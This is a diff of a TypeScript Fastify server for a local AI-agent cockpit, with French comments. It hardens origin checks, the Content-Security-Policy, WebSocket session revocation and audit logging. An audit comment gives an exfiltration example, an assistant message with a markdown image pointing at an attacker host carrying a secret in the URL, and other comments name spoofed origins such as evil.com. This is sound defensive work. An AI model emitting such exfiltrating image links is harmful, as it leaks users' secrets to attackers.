@@ -4,7 +4,7 @@
 // Le bootstrap (token, reconciliation, MCP, web-push, signal handlers, listen)
 // est dans `index.ts`.
 import { existsSync, realpathSync, statSync } from "node:fs";
-import { basename, resolve, sep } from "node:path";
+import { basename, isAbsolute, resolve, sep } from "node:path";
 import { createHash } from "node:crypto";
 import Fastify, {
   type FastifyInstance,
@@ -16,7 +16,6 @@ import cookie from "@fastify/cookie";
 import type { WebSocket } from "ws";
 
 import {
-  archiveProject,
   completeClientCommand,
   conversationsForProject,
   createAuthSession,
@@ -24,6 +23,7 @@ import {
   createPatchProposal,
   createProject,
   decidePatchProposal,
+  db,
   decideWorkOrder,
   getAuthSession,
   getConversation,
@@ -32,13 +32,16 @@ import {
   getProjectBySlug,
   getSetting,
   getWorkOrder,
+  auditSid,
   insertAuditEvent,
+  isAuthSessionActive,
   insertMessage,
   insertProjectWorkOrder,
   listActiveAuthSessions,
-  listAuditEvents,
+  listAuditEventsPage,
   listConversations,
   setConversationArchived,
+  setProjectArchived,
   listMessages,
   listPatchProposals,
   listProjectWorkOrders,
@@ -49,6 +52,7 @@ import {
   setSetting,
   updateConversation,
   updateProject,
+  DB_PATH,
 } from "./db.ts";
 import {
   ensureRepoExists,
@@ -90,15 +94,22 @@ import { registerWorkflowsRoutes } from "./workflows/routes.ts";
 import { registerAgenticRoutes } from "./agentic/routes.ts";
 import { registerEngineRoutes } from "./engine/routes.ts";
 import { normalizeApprovalDecision } from "./approval_decision.ts";
+import { registerProjectEditorRoutes } from "./editor/project_routes.ts";
 import { registerEditorRoutes } from "./editor/routes.ts";
 import { registerCouncilRoutes } from "./council/routes.ts";
 import { registerMarketplaceRoutes } from "./connectors_marketplace/routes.ts";
+import { ProjectBuildCoordinator } from "./projects/builds.ts";
+import { registerProjectBuildRoutes, STATIC_PREVIEW_CSP } from "./projects/build_routes.ts";
 import { registerProjectLifecycleRoutes } from "./projects/routes.ts";
 import { registerAutonomyRoutes } from "./autonomy/routes.ts";
+import { quarantineJobDecision, quarantineOrphanWorktree } from "./jobs/worktree.ts";
+import { getJob } from "./jobs/store.ts";
 import { startAutonomyDaemon } from "./autonomy/daemon.ts";
 import { registerRoutinesRoutes } from "./routines/routes.ts";
 import { startRoutinesScheduler } from "./routines/scheduler.ts";
 import { registerMemoryV2Routes } from "./routes/memory_v2.ts";
+import { registerUsageRoutes } from "./routes/usage.ts";
+import { registerCodexConnectionRoutes } from "./connectors/codex_connection_routes.ts";
 import { applyPatchProposal, PatchApplyError } from "./projects/apply.ts";
 import { reviewPatchWithCouncil } from "./projects/review.ts";
 import { getSandboxStatus, WriteRefusedError } from "./projects/guards.ts";
@@ -110,6 +121,7 @@ import {
   getMemoryItem,
   listMemoryItems,
   MEMORY_KINDS,
+  MEMORY_SOURCE_TYPES,
   MEMORY_STATUSES,
   MemoryValidationError,
   memoryStatus,
@@ -128,13 +140,22 @@ import { createLoginFailureTracker } from "./safety/auth_guards.ts";
 import { patchConversation } from "./handlers/conversations.ts";
 import { log } from "./logger.ts";
 import {
+  AUDIT_LIMITE_DEFAUT,
+  AUDIT_LIMITE_MAX,
+  projeterEvenementAudit,
+} from "./audit_view.ts";
+import {
   allConnectorInfo,
   clearCooldown,
   connectorInfo,
   getConnector,
+  listConnectors,
+  probeAllConnectorInfo,
+  probeConnectorInference,
   setKilled,
   setTier2Enabled,
   tier2Enabled,
+  isKilled,
 } from "./connectors/registry.ts";
 import { messagesToHistoryTurns, runTurn } from "./orchestrator.ts";
 import { summarizeTurns, windowForMode } from "./council/history_window.ts";
@@ -146,6 +167,7 @@ import { registerPushRoutes } from "./push/routes.ts";
 import { registerMCPRoutes } from "./mcp/routes.ts";
 import {
   addAllowedRoot,
+  motifRefusConfinement,
   allowedRoots,
   autoVerifyEnabled,
   cancelExecution,
@@ -153,10 +175,13 @@ import {
   getSandboxState,
   getActiveRunCount,
   isPathAllowed,
+  removeAllowedRoot,
   setAutoVerify,
   startExecution,
 } from "./executor.ts";
 import { cliAvailable } from "./connectors/process.ts";
+import { buildRevision } from "./build_revision.ts";
+import { degradationSnapshot, isDegraded } from "./health/degradation.ts";
 import type {
   ClientCommand,
   SendCommand,
@@ -249,7 +274,7 @@ export function readUiPrefs(): UiPrefs {
 }
 
 /** Exécutants acceptés pour un ordre de travail (borne le brouillon persisté). */
-const WORK_ORDER_EXECUTORS = ["claude-code", "codex", "gemini"];
+const WORK_ORDER_EXECUTORS = ["claude-code", "codex"];
 
 export interface WorkOrderDraft {
   projectPath: string;
@@ -386,6 +411,13 @@ function parseSendCommand(raw: unknown): SendCommand | string {
     maxRounds = Math.max(1, Math.min(c.maxRounds, 10));
   }
   const shareThinking = typeof c.shareThinking === "boolean" ? c.shareThinking : undefined;
+  if (
+    c.expectedProjectId !== undefined &&
+    c.expectedProjectId !== null &&
+    (typeof c.expectedProjectId !== "string" || c.expectedProjectId.length === 0)
+  ) {
+    return "expectedProjectId invalide";
+  }
   return {
     type: "send",
     conversationId: c.conversationId,
@@ -395,6 +427,7 @@ function parseSendCommand(raw: unknown): SendCommand | string {
     judgeId: typeof c.judgeId === "string" ? c.judgeId : undefined,
     maxRounds,
     shareThinking,
+    expectedProjectId: c.expectedProjectId as string | null | undefined,
   };
 }
 
@@ -463,9 +496,20 @@ function validateContextPath(input: string): { ok: true; canonical: string } | {
 export interface BuildAppOptions {
   /** Port HTTP. Sert à construire ALLOWED_ORIGINS et à exposer dans /api/settings. */
   port?: number;
+  /**
+   * Lab E2E : n'exécute aucun bootstrap adapter/subprocess.
+   * Interdit en NODE_ENV=production (fail-closed).
+   */
+  labIsolated?: boolean;
+  /**
+   * Racine statique jetable du laboratoire E2E. Une production ne peut jamais
+   * rediriger son bundle par cette option.
+   */
+  staticRoot?: string;
 }
 
 export interface BuiltApp {
+  projectBuilds: ProjectBuildCoordinator;
   app: FastifyInstance;
   broadcast: (event: ServerEvent) => void;
   clients: Set<WebSocket>;
@@ -477,6 +521,12 @@ export interface BuiltApp {
 }
 
 export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
+  if (opts.labIsolated && process.env.NODE_ENV === "production") {
+    throw new Error("labIsolated interdit en NODE_ENV=production");
+  }
+  if (opts.staticRoot !== undefined && (!opts.labIsolated || !isAbsolute(opts.staticRoot))) {
+    throw new Error("staticRoot absolu réservé au laboratoire E2E");
+  }
   const PORT = opts.port ?? Number(process.env.COUNCIL_PORT || 8787);
 
   // Audit sécu 2026-06-15 (F8) — le bypass auth /api/eval/* ne doit JAMAIS
@@ -489,80 +539,97 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
     );
   }
 
-  // Origines autorisées : seule l'UI locale/réseau privé peut parler au backend.
-  // Bloque une page web tierce (ex: evil.com) qui tenterait d'atteindre le serveur local.
-  const ALLOWED_ORIGINS = new Set([
+  // Origines autorisées : comparaison EXACTE schéma + hôte + port, sur l'origine
+  // canonicalisée. Bloque une page web tierce (ex: evil.com) ouverte dans le
+  // navigateur de Bibi qui tenterait de piloter le cockpit authentifié — requête
+  // mutante et surtout ouverture de WebSocket cross-origin, que la politique
+  // same-origin du navigateur ne bloque pas d'elle-même.
+  //
+  // Historique du défaut corrigé : la règle précédente ne comparait exactement
+  // que dans son premier test, puis retombait sur le seul HOSTNAME — schéma et
+  // port ignorés — via des branches loopback / *.ts.net / boby*.local / RFC 1918
+  // / ULA IPv6. Mesure du 2026-08-21 (oracle tests/e2e/_audit_ws2.mjs) : 5 des
+  // 6 origines usurpées étaient ACCEPTÉES sur /ws, dont http://127.0.0.1:9999,
+  // http://192.168.1.66:8080 et https://evil.ts.net (tout tailnet d'autrui).
+  // Ces branches ne desservaient AUCUN client légitime : le serveur n'écoute que
+  // sur la boucle locale (index.ts, listen host 127.0.0.1) et les deux ingress
+  // publics sont des proxies (Cloudflare, Funnel Tailscale). Toute origine
+  // légitime supplémentaire passe désormais par BOBY_EXTRA_ORIGINS — le Funnel
+  // Tailscale COMPRIS, qui ne tenait qu'à la branche `.ts.net`.
+  //
+  // Ce que ce contrôle ne fait pas : l'en-tête Origin est déclarative. Elle n'est
+  // digne de foi que posée par un navigateur, où aucun JavaScript de page ne peut
+  // la modifier ; un client programmatique la forge librement. Ce n'est donc pas
+  // une authentification, c'est une barrière anti-CSRF.
+
+  /**
+   * Canonicalise une origine : « HTTPS://X:443/ » → « https://x ». Sans ça une
+   * valeur Doppler portant un slash final, une majuscule ou le port par défaut
+   * explicite ne correspondrait jamais à l'en-tête réellement envoyé.
+   *
+   * Renvoie null pour une origine inexploitable — donc refusée : chaîne illisible
+   * (en-têtes Origin dupliqués que Node a joints par « , », valeur vide), ou
+   * schéma non hiérarchique dont `URL.origin` vaut littéralement la chaîne
+   * "null" (file://, iframe sandbox).
+   */
+  function canonicalOrigin(value: string): string | null {
+    let canonical: string;
+    try {
+      canonical = new URL(value).origin;
+    } catch {
+      return null;
+    }
+    return canonical === "null" ? null : canonical;
+  }
+
+  const ALLOWED_ORIGINS = new Set<string>();
+  let entreesIgnorees = 0;
+  for (const raw of [
     `http://localhost:5173`,
     `http://127.0.0.1:5173`,
     `http://localhost:${PORT}`,
     `http://127.0.0.1:${PORT}`,
-  ]);
-  if (process.env.BOBY_EXTRA_ORIGINS) {
-    for (const orig of process.env.BOBY_EXTRA_ORIGINS.split(",")) {
-      const trimmed = orig.trim();
-      if (trimmed) ALLOWED_ORIGINS.add(trimmed);
+    ...(process.env.BOBY_EXTRA_ORIGINS ?? "").split(","),
+  ]) {
+    const trimmed = raw.trim();
+    if (!trimmed) continue;
+    const canonical = canonicalOrigin(trimmed);
+    if (canonical === null) {
+      // Entrée illisible : ignorée — sens restrictif — plutôt que fatale : une
+      // faute de frappe dans Doppler ne doit pas laisser le cockpit hors
+      // service. Signalée par sa LONGUEUR, jamais par son contenu : écrire la
+      // valeur brute d'une variable d'environnement mal saisie dans un journal
+      // append-only, c'est risquer d'y graver un secret collé par erreur — même
+      // classe de défaut que les sid en clair d'`audit_events`. Le redactor est
+      // à motifs (redact.ts) et ne couvre pas une chaîne quelconque. Le journal
+      // `origin.allowlist` ci-dessous dit ce qui a été RETENU : comparer les
+      // deux suffit à retrouver l'entrée fautive dans Doppler.
+      entreesIgnorees += 1;
+      log("error", { msg: "origin.allowlist.entree_illisible", longueur: trimmed.length });
+      continue;
     }
+    ALLOWED_ORIGINS.add(canonical);
   }
+  // Publié à chaque démarrage : c'est la seule façon de VOIR quelles origines
+  // sont réellement autorisées après un redémarrage. Une origine légitime
+  // absente de Doppler ne se manifeste sinon que par des 403 depuis un
+  // téléphone, symptôme muet et pénible à rattacher à sa cause.
+  log("event", {
+    msg: "origin.allowlist",
+    origines: [...ALLOWED_ORIGINS],
+    ignorees: entreesIgnorees,
+  });
 
   function originAllowed(origin: string | undefined): boolean {
-    if (!origin) return true; // Pas d'Origin = appel non-navigateur (curl, tests) → toléré en local.
-    if (ALLOWED_ORIGINS.has(origin)) return true;
-
-    try {
-      const url = new URL(origin);
-      const host = url.hostname;
-
-      // Autoriser localhost et loopbacks
-      if (host === "localhost" || host === "127.0.0.1" || host === "::1") return true;
-
-      // Autoriser uniquement les domaines mDNS Tailscale (*.ts.net) et les
-      // hôtes mDNS du genre boby*.local (pas n'importe quel .local — un
-      // service malveillant pouvant publier "evil.local" sur le LAN
-      // exploiterait sinon cette permissivité).
-      if (host.endsWith(".ts.net")) return true;
-      if (/^boby[a-z0-9-]*\.local$/i.test(host)) return true;
-
-      // Autoriser les plages d'IP privées RFC 1918 et Tailscale (IPv4)
-      // 10.0.0.0 – 10.255.255.255
-      // 100.64.0.0 - 100.127.255.255 (Tailscale CGNAT)
-      // 172.16.0.0 – 172.31.255.255
-      // 192.168.0.0 – 192.168.255.255
-      const parts = host.split(".").map(Number);
-      if (
-        parts.length === 4 &&
-        parts.every((x) => Number.isInteger(x) && x >= 0 && x <= 255)
-      ) {
-        const [a, b] = parts;
-        if (a === 10) return true;
-        if (a === 100 && b >= 64 && b <= 127) return true;
-        if (a === 172 && b >= 16 && b <= 31) return true;
-        if (a === 192 && b === 168) return true;
-      }
-
-      // Autoriser les plages d'IP privées IPv6
-      // Unique Local Addresses (fc00::/7) et Link-Local (fe80::/10)
-      // Note : URL.hostname conserve les crochets [...] pour IPv6 (vérifié
-      // empiriquement : new URL("http://[fe80::1]").hostname === "[fe80::1]")
-      // donc on les strip avant le test de préfixe.
-      if (host.includes(":")) {
-        const cleanHost =
-          host.startsWith("[") && host.endsWith("]") ? host.slice(1, -1) : host;
-        const lower = cleanHost.toLowerCase();
-        if (
-          lower.startsWith("fe8") ||
-          lower.startsWith("fe9") ||
-          lower.startsWith("fea") ||
-          lower.startsWith("feb") ||
-          lower.startsWith("fc") ||
-          lower.startsWith("fd")
-        ) {
-          return true;
-        }
-      }
-    } catch {
-      // URL malformée
-    }
-    return false;
+    // Pas d'en-tête Origin : navigation de premier niveau, chargement d'asset,
+    // rappel OAuth, curl, sonde de santé, app.inject des tests. MESURÉ sur un
+    // vrai Chromium le 2026-08-21 : un navigateur n'envoie PAS d'Origin sur une
+    // navigation ni sur un GET même-origine. Refuser ici répondrait 403 au
+    // chargement du cockpit lui-même — ce hook garde AUSSI les fichiers
+    // statiques. Le durcissement de ce cas est une décision séparée.
+    if (!origin) return true;
+    const canonical = canonicalOrigin(origin);
+    return canonical !== null && ALLOWED_ORIGINS.has(canonical);
   }
 
   // --- État rate-limit (closure, audit Antigravity P1 #1) ----------------
@@ -626,15 +693,22 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
     //   script change, recalculer : sha256(contenu entre <script>…</script>) base64.
     // - connect-src : 'https:' large RETIRÉ (le front ne fait que du fetch self + WebSocket
     //   same-origin) → réduit le canal d'exfil en cas de XSS.
+    // - img-src : 'https:' large RETIRÉ pour la même raison (audit 2026-08-21). Un message
+    //   assistant contenant ![](https://attaquant/?x=secret) est rendu en <img> par
+    //   ChatThread.tsx (react-markdown, aucun override `img`, aucune sanitization) et la
+    //   requête sortante exfiltre. Vérifié avant retrait : le front ne charge AUCUNE image
+    //   distante (les 41 icon_url du catalogue sont des emoji, icônes/manifest/médias
+    //   sont en 'self'). 'data:' et 'blob:' conservés : ils n'émettent aucune requête.
     // - style-src 'unsafe-inline' CONSERVÉ volontairement (le retirer casserait les styles inline).
+    const staticPreview = (_req.routeOptions.config as { bobyStaticPreview?: boolean }).bobyStaticPreview === true;
     reply.header(
       "Content-Security-Policy",
-      "default-src 'self'; script-src 'self' 'sha256-yByn3upImwbec4fUkXA7dRZiLYHrDisBxBCHq4kYG5A='; style-src 'self' 'unsafe-inline'; img-src 'self' data: blob: https:; font-src 'self' data:; connect-src 'self' wss:; frame-ancestors 'none'; base-uri 'self'; form-action 'self'",
+      staticPreview ? STATIC_PREVIEW_CSP : "default-src 'self'; script-src 'self' 'sha256-yByn3upImwbec4fUkXA7dRZiLYHrDisBxBCHq4kYG5A='; style-src 'self' 'unsafe-inline'; img-src 'self' data: blob:; font-src 'self' data:; connect-src 'self' wss:; frame-ancestors 'none'; base-uri 'self'; form-action 'self'",
     );
     reply.header("Strict-Transport-Security", "max-age=31536000; includeSubDomains; preload");
-    reply.header("X-Frame-Options", "DENY");
+    reply.header("X-Frame-Options", staticPreview ? "SAMEORIGIN" : "DENY");
     reply.header("X-Content-Type-Options", "nosniff");
-    reply.header("Referrer-Policy", "same-origin");
+    reply.header("Referrer-Policy", staticPreview ? "no-referrer" : "same-origin");
     // Spec 004 (dictée) : microphone autorisé pour la seule origine servie ; sans
     // `(self)`, Chrome refuse la reconnaissance vocale même si l'utilisateur
     // accepte (finding Codex P1). Tout le reste reste fermé.
@@ -697,7 +771,7 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
       const rkey = isLogin
         ? `login:${req.ip}`
         : authed
-          ? `sid:${req.cookies?.[SESSION_COOKIE] ?? "?"}`
+          ? `sid:${auditSid(req.cookies?.[SESSION_COOKIE] ?? "?")}`
           : `ip:${req.ip}`;
       const limit = isLogin ? RATE_MAX_LOGIN : RATE_MAX_AUTHED;
       if (!checkRate(rkey, limit)) {
@@ -710,6 +784,39 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
 
   // --- Diffusion WebSocket -------------------------------------------------
   const clients = new Set<WebSocket>();
+  // Registre de TOUTE socket authentifiée -> sa session. Distinct de `clients`,
+  // qui ne sert qu'à `broadcast` et ne doit pas recevoir les sockets terminal.
+  // /ws/terminal souffre du même défaut que /ws — session vérifiée au seul
+  // upgrade — et doit donc être fermée par la même révocation.
+  const authedSockets = new Map<WebSocket, string>();
+
+  /** Enregistre une socket authentifiée et la retire d'elle-même à sa fermeture. */
+  function trackAuthedSocket(ws: WebSocket, sid: string): void {
+    authedSockets.set(ws, sid);
+    ws.on("close", () => authedSockets.delete(ws));
+  }
+
+  /**
+   * Ferme les WebSockets d'une session révoquée. `isAuthed` n'est évalué qu'à
+   * l'upgrade : sans cette fermeture active, une socket ouverte survivait à la
+   * révocation ET à la déconnexion, continuait de recevoir tout le flux de
+   * `broadcast` (qui ne filtre par aucune session) et de traiter les commandes
+   * entrantes, alors que le même cookie était refusé en HTTP (mesuré 2026-08-21).
+   * Renvoie le nombre de sockets fermées.
+   */
+  function closeSocketsForSid(sid: string): number {
+    let closed = 0;
+    for (const [ws, owner] of authedSockets) {
+      if (owner !== sid) continue;
+      try {
+        ws.close(1008, "session révoquée");
+      } catch {
+        /* socket déjà morte : purgée au close */
+      }
+      closed += 1;
+    }
+    return closed;
+  }
   function broadcast(event: ServerEvent): void {
     const data = JSON.stringify(event);
     for (const ws of clients) {
@@ -735,6 +842,18 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
   // proxies sans polluer le flux applicatif. `unref()` pour ne pas retenir le
   // process (tests, arrêt propre).
   const wsPing = setInterval(() => {
+    // Filet pour ce que la fermeture active ne couvre pas : expiration du TTL.
+    // Une lecture par socket toutes les 25 s — délibérément PAS à chaque trame
+    // reçue : le driver SQLite est synchrone, un contrôle par trame offrirait à
+    // une socket authentifiée un levier d'amplification.
+    // isAuthSessionActive et NON getAuthSession : ce dernier fait glisser
+    // expires_at de 12 h à chaque appel, donc une socket ouverte prolongerait sa
+    // session indéfiniment et ce filet annulerait l'expiration au lieu de la
+    // faire respecter.
+    for (const [ws, sid] of authedSockets) {
+      if (isAuthSessionActive(sid)) continue;
+      try { ws.close(1008, "session expirée"); } catch { /* déjà morte */ }
+    }
     for (const ws of clients) {
       try { ws.ping(); } catch { /* socket déjà morte : purgée au close */ }
     }
@@ -754,8 +873,14 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
       socket.close(1008, "non authentifié");
       return;
     }
-    const wsSid = req.cookies?.[SESSION_COOKIE] ?? "?";
+    const sid = req.cookies?.[SESSION_COOKIE] ?? "?";
+    // Deux valeurs distinctes, et les confondre est SILENCIEUX : le registre doit
+    // garder le sid RÉEL (c'est à lui que closeSocketsForSid compare), la clé de
+    // rate-limit et d'audit doit être l'empreinte. La fusion automatique de ces
+    // deux correctifs produit l'inverse et ferme zéro socket.
+    const wsSid = auditSid(sid);
     clients.add(socket);
+    trackAuthedSocket(socket, sid);
     socket.on("message", async (raw: Buffer) => {
       let payload: unknown;
       try {
@@ -775,8 +900,7 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
         const ctrl = discussionControllers.get(cmd.conversationId);
         if (ctrl) {
           ctrl.abort();
-          discussionControllers.delete(cmd.conversationId);
-          broadcast({ type: "discussion.stopped", conversationId: cmd.conversationId });
+          // Keep ownership until runTurn and its child processes have settled.
         }
         return;
       }
@@ -790,19 +914,20 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
         socket.send(JSON.stringify({ type: "error", message: "Trop de commandes (rate-limit WS)" }));
         return;
       }
-      // Discussion : créer un controller d'abort
-      let signal: AbortSignal | undefined;
-      if (cmd.mode === "discussion") {
-        const existing = discussionControllers.get(cmd.conversationId);
-        if (existing) existing.abort();
-        const ctrl = new AbortController();
-        discussionControllers.set(cmd.conversationId, ctrl);
-        signal = ctrl.signal;
+      // One active turn per conversation, including Direct and Agentique.
+      if (discussionControllers.has(cmd.conversationId)) {
+        socket.send(JSON.stringify({ type: "error", message: "Un tour est encore actif dans cette conversation." }));
+        return;
       }
-      await runTurn(cmd, broadcast, signal);
-      // Nettoyage du controller si pas déjà supprimé
-      if (cmd.mode === "discussion") {
-        discussionControllers.delete(cmd.conversationId);
+      const ctrl = new AbortController();
+      discussionControllers.set(cmd.conversationId, ctrl);
+      try {
+        await runTurn(cmd, broadcast, ctrl.signal);
+      } finally {
+        if (discussionControllers.get(cmd.conversationId) === ctrl) {
+          discussionControllers.delete(cmd.conversationId);
+          if (ctrl.signal.aborted) broadcast({ type: "discussion.stopped", conversationId: cmd.conversationId });
+        }
       }
     });
     socket.on("close", () => clients.delete(socket));
@@ -860,8 +985,8 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
       ...sessionCookieBaseOpts(),
       maxAge: SESSION_TTL,
     });
-    insertAuditEvent("auth.login", session.id, { ip, ua });
-    insertAuditEvent("auth.session.opened", session.id, { ip, ua });
+    insertAuditEvent("auth.login", auditSid(session.id), { ip, ua });
+    insertAuditEvent("auth.session.opened", auditSid(session.id), { ip, ua });
     return { ok: true };
   });
 
@@ -869,8 +994,9 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
     const sid = req.cookies?.[SESSION_COOKIE];
     if (sid) {
       revokeAuthSession(sid);
-      insertAuditEvent("auth.logout", sid, {});
-      insertAuditEvent("auth.session.closed", sid, { reason: "logout" });
+      closeSocketsForSid(sid);
+      insertAuditEvent("auth.logout", auditSid(sid), {});
+      insertAuditEvent("auth.session.closed", auditSid(sid), { reason: "logout" });
     }
     // Attributs identiques au setCookie — sinon clear ignoré par le navigateur.
     reply.clearCookie(SESSION_COOKIE, sessionCookieBaseOpts());
@@ -901,7 +1027,7 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
   app.post("/api/auth/rotate", async (req, reply) => {
     const sid = req.cookies?.[SESSION_COOKIE] ?? "?";
     const newToken = rotateAuthToken();
-    insertAuditEvent("auth.token.rotated", sid, {
+    insertAuditEvent("auth.token.rotated", auditSid(sid), {
       ip: req.ip ?? null,
       ua: req.headers["user-agent"] ?? null,
     });
@@ -922,6 +1048,10 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
     return {
       sessions: sessions.map((s) => ({
         idPrefix: s.id.slice(0, 8),
+        // Trait d'union entre ce panneau et le journal d'audit : celui-ci
+        // n'expose plus que l'empreinte du sid. Sans cette clé, une ligne
+        // d'audit suspecte ne serait plus rattachable à une session à révoquer.
+        auditRef: auditSid(s.id),
         createdAt: s.created_at,
         lastSeenAt: s.last_seen_at,
         expiresAt: s.expires_at,
@@ -942,9 +1072,11 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
     const target = sessions.find((s) => s.id.startsWith(idPrefix));
     if (!target) return reply.code(404).send({ error: "session introuvable" });
     revokeAuthSession(target.id);
-    insertAuditEvent("auth.session.closed", target.id, {
+    const revoker = req.cookies?.[SESSION_COOKIE];
+    closeSocketsForSid(target.id);
+    insertAuditEvent("auth.session.closed", auditSid(target.id), {
       reason: "manual_revoke",
-      revokedBy: req.cookies?.[SESSION_COOKIE] ?? null,
+      revokedBy: revoker ? auditSid(revoker) : null,
     });
     return { ok: true, revokedIdPrefix: target.id.slice(0, 8) };
   });
@@ -956,17 +1088,33 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
   const BUILD_HASH = String(Date.now());
 
   // Public minimal : ne fuit aucune info d'inventaire (audit Codex v0.2.0).
-  app.get("/api/health", async () => ({ ok: true }));
+  //
+  // `degraded` est le seul champ ajouté au contrat public : un booléen, sans
+  // code ni détail. Il existe parce qu'un 200 `{"ok":true}` a masqué, le
+  // 2026-08-20, un pipeline jobs qui bouclait à ~49 erreurs/seconde. Une gate
+  // de déploiement DOIT exiger `ok === true && degraded === false` ; le code
+  // HTTP seul ne prouve plus rien. `ok` reste la liveness (le process répond),
+  // pour ne pas transformer une dégradation interne en panne vue de l'extérieur.
+  app.get("/api/health", async function healthLiveness() {
+    return { ok: true, degraded: isDegraded() };
+  });
   // PR-CLEANUP v0.89.2 : /health racine pour monitoring externe
   // (uptime monitors, healthchecks.io, etc.). Différent de /api/health/*.
   // Pas sous /api/* donc pas soumis à l'auth hook.
+  // BOBY-AUDIT-0011 : `/health` et `/api/version` annonçaient DEUX versions
+  // différentes (`0.92.0` et `0.2.1-audit-fixes`), dont aucune ne référençait
+  // le commit déployé. Une seule version fait foi, et elle porte la révision.
+  // `revision: null` est assumé : mieux vaut l'absence de réponse qu'une
+  // valeur inventée.
   app.get("/health", async () => ({
     ok: true,
     version: BOBY_VERSION,
+    revision: buildRevision(),
     uptime_s: Math.floor(process.uptime()),
   }));
   app.get("/api/version", async () => ({
-    version: "0.2.1-audit-fixes",
+    version: BOBY_VERSION,
+    revision: buildRevision(),
     build_id: BUILD_HASH,
     ts: new Date().toISOString(),
   }));
@@ -981,73 +1129,99 @@ export async function buildApp(opts: BuildAppOptions = {}): Promise<BuiltApp> {
   // NB : bootstrapMCPServers() est appelé séparément depuis index.ts (bootstrap process).
   registerMCPRoutes(app);
 
+  // Détail des dégradations : authed (les codes et détails décrivent
+  // l'intérieur du système). Source unique du diagnostic quand /api/health
+  // renvoie degraded:true.
+  app.get("/api/health/degradation", async function healthDegradation() {
+    // `ts` vient du snapshot : c'est l'instant du CALCUL, pas celui de la
+    // réponse. Un opérateur doit pouvoir dire de quand date le verdict.
+    return { ok: true, ...degradationSnapshot() };
+  });
+
   // Readiness détaillée : authed, et CLI checks cachés 30s pour éviter de
   // spawner `--version` à chaque hit.
-  let readinessCache: { ts: number; data: unknown } | null = null;
+  let readinessCache: { ts: number; configuration: string; data: unknown } | null = null;
   app.get("/api/health/readiness", async () => {
     const NOW = Date.now();
-    if (readinessCache && NOW - readinessCache.ts < 30_000) return readinessCache.data;
-    const cli: Record<string, boolean> = {};
-    await Promise.all(
-      ["claude", "codex", "gemini", "kimi", "docker", "ollama"].map(async (c) => {
-        cli[c] = await cliAvailable(c);
+    // BOBY-AUDIT-0012 : la readiness doit refléter la configuration EFFECTIVE.
+    // Elle sondait `gemini` alors que le connecteur utilise `agy`/GEMINI_CLI, et
+    // testait `<cwd>/data/council.sqlite` en ignorant BOBY_DB_PATH — deux
+    // signaux faux sur une instance isolée.
+    //
+    // Un connecteur sous KILL SWITCH n'est jamais sondé : `null` signifie
+    // « non sondé, désactivé », ce qui n'est ni `true` ni `false`. C'est aussi
+    // ce qui garantit qu'aucune commande AGY/Gemini n'est lancée tant que le
+    // kill switch est posé.
+    const cli: Record<string, boolean | null> = {};
+    const binairesConnecteurs: { id: string; bin: string }[] = [
+      { id: "claude", bin: "claude" },
+      { id: "codex", bin: "codex" },
+      { id: "gemini", bin: process.env.GEMINI_CLI || "agy" },
+      { id: "kimi", bin: "kimi" },
+    ];
+    const configuration = JSON.stringify(binairesConnecteurs.map(({ id, bin }) => [id, bin, isKilled(id)]));
+    if (readinessCache && readinessCache.configuration === configuration && NOW - readinessCache.ts < 30_000) {
+      return readinessCache.data;
+    }
+    await Promise.all([
+      ...binairesConnecteurs.map(async ({ id, bin }) => {
+        if (isKilled(id)) {
+          cli[id] = null;
+          return;
+        }
+        cli[id] = await cliAvailable(bin);
       }),
-    );
-    const dbPath = resolve(process.cwd(), "data/council.sqlite");
+      ...["docker", "ollama"].map(async (bin) => {
+        cli[bin] = await cliAvailable(bin);
+      }),
+    ]);
+    // Un killswitch peut changer pendant l'attente d'une autre sonde.
+    for (const { id } of binairesConnecteurs) {
+      if (isKilled(id)) cli[id] = null;
+    }
     const data = {
       ok: true,
       ts: new Date().toISOString(),
       uptime_sec: Math.round((NOW - BOOT_TS) / 1000),
-      db: existsSync(dbPath),
+      db: existsSync(DB_PATH),
+      db_path_source: process.env.BOBY_DB_PATH ? "BOBY_DB_PATH" : "defaut",
       cli,
       activeRuns: getActiveRunCount(),
     };
-    readinessCache = { ts: NOW, data };
+    readinessCache = { ts: NOW, configuration, data };
     return data;
   });
 
-  // Health agents agrégé (authed) : un seul appel pour récupérer le statut
-  // de tous les connecteurs avec leur latence. Source unique pour le donut
-  // de santé du SystemPanel V3 et pour le monitoring externe (cron, push).
-  // Cache court (5s) pour éviter de spammer les healthChecks si plusieurs
-  // tabs UI rafraîchissent en parallèle.
+  // Health agents agrégé (authed) : lecture légère du préflight et du dernier
+  // résultat d'inférence mémorisé. La vraie sonde, potentiellement payante, ne
+  // part que sur POST /api/connectors/test à la demande explicite.
   let healthAgentsCache: { ts: number; data: unknown } | null = null;
   app.get("/api/health/agents", async () => {
     const NOW = Date.now();
     if (healthAgentsCache && NOW - healthAgentsCache.ts < 5_000) {
       return healthAgentsCache.data;
     }
-    const infos = await allConnectorInfo();
-    const agents = await Promise.all(
-      infos.map(async (info) => {
-        // info.health peut être null (Tier 2 skip). On re-check pour avoir
-        // une latence mesurée par cet endpoint (utile au monitoring).
-        const t0 = Date.now();
-        const c = getConnector(info.id);
-        let ok = false;
-        let detail = "no connector";
-        if (c) {
-          try {
-            const h = await c.healthCheck();
-            ok = h.ok;
-            detail = h.detail ?? (h.ok ? "ok" : "unknown");
-          } catch (err) {
-            ok = false;
-            detail = `healthCheck threw: ${String(err)}`;
-          }
-        }
-        return {
-          id: info.id,
-          displayName: info.displayName,
-          tier: info.tier,
-          kind: info.kind,
-          enabled: info.enabled,
-          ok,
-          detail,
